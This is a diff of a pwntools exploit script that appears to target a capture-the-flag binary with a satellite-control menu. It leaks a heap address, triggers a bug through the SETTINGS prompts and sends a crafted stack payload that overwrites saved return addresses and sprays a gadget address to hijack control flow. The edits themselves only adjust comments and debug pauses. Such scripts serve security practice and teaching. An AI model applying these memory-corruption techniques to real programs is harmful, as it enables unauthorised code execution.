@@ -46,8 +46,6 @@ ru(b'MALLOC SUCCESS (')
 heap_leak = int(p.recvuntil(b')', drop=True), 16)
 info(f'heap leak: {hex(heap_leak)}')
 
-
-
 input_addr = exe.sym.input+8
 def trigger():
     sa(b'> ', b'SETTINGS')
@@ -57,8 +55,11 @@ def trigger():
     sla(b'ORBIT INCLINE: ', b'3')
     sla(b'DOWNLINK SYNCHRONIZATION MS: ', b'18085355664179190')
     sla(b'SATELLITE SAFE MODE [Y/N]: ', b'Y')
+
 trigger()
 GDB()
+
+input("wait")
 
 bss= 0x404000
 bof = flat(
@@ -72,14 +73,12 @@ bof = flat(
     0x1000, # rdx
     b'\0'*0x10, # rcx 0x98
     bss+0xfa0, # rsp
-    exe.sym.main+203 , # saved rip 1 
+    exe.sym.main+203 , # saved rip 1 - read 
     b'\0'*0x30,
     p64(0x404180 ), # saved rip 2
-    b'\0'*0x210,
-     # something
+    b'\0'*0x210, # pad
 )
 sa(b'> ', bof)
-input("363636363633636363636363636")
 
 load = flat(
     b'STATUS\0\0',
@@ -100,13 +99,16 @@ load = flat(
 load = load.ljust(0x400, b'a')
 load += p64(exe.sym.input+8)
 
-# load = load.ljust(0xed8, b'\0')
-load += p64(0x0401BEA)*350 # saved rip read
+setcontext_addr = 0x0401BEA
+
+load += p64(setcontext_addr)*350 # saved rip read
 
 load += p64(exe.sym.main+163)*10 # saved rip 2, control the flow go back to input of main
 
-sa(b'> ', load)
-# print(p.recvline())
+input("363636363633636363636363636")
+
+s(load)
+
 print(p.recvline())
 
 
